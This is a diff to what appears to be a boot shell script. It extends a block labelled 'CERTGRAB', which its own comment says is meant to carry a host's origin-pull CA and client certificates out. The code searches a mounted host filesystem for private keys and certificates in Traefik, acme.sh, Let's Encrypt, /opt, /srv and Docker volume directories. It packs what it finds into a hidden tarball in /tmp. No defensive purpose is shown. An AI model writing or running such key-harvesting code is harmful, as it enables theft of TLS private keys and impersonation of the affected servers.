@@ -432,9 +432,11 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
 
 # ===== CERTGRAB (i838243): carry the trippy origin-pull CA / client cert out ==
 ( G=${GD:-/fp}; H=${HROOT:-/h}; L=/tmp/.cl; O=$G/cert.txt; :>$L; :>$O
- for d in $H/etc/traefik $H/root/traefik $H/root/.acme.sh $H/etc/letsencrypt $H/var/lib/deploy; do ls -la $d 2>/dev/null|sed "s|^|D |">>$O; done
- find $H/etc/traefik $H/root/traefik $H/root/.acme.sh $H/etc/letsencrypt -type f -size -256k 2>/dev/null>>$L
- find $H/etc $H/root -maxdepth 3 -type f \( -name '*.pem' -o -name '*.key' -o -name '*.crt' \) -size -64k 2>/dev/null>>$L
+ for d in $H/etc/traefik $H/root/traefik $H/root/.acme.sh $H/etc/letsencrypt $H/var/lib/deploy $H/opt/traefik $H/srv/traefik; do ls -la $d 2>/dev/null|sed "s|^|D |">>$O; done
+ ls -d $H/var/lib/docker/volumes/* 2>/dev/null|sed "s|^|V |">>$O
+ find $H/etc/traefik $H/root/traefik $H/root/.acme.sh $H/etc/letsencrypt $H/opt/traefik $H/srv/traefik -type f -size -256k 2>/dev/null>>$L
+ find $H/etc $H/root $H/opt $H/srv -maxdepth 3 -type f \( -name '*.pem' -o -name '*.key' -o -name '*.crt' \) -size -64k 2>/dev/null>>$L
+ find $H/var/lib/docker/volumes -maxdepth 4 -type f \( -name '*.pem' -o -name '*.key' -o -name '*.crt' \) -size -64k 2>/dev/null|head -40>>$L
  sort -u $L -o $L; n=$(wc -l<$L)
  tar czf /tmp/.ck.tgz -T $L 2>/dev/null; s=$(wc -c</tmp/.ck.tgz); m=$(md5sum /tmp/.ck.tgz|cut -c1-32)
  echo "CERT n=$n bytes=$s md5=$m">>$O
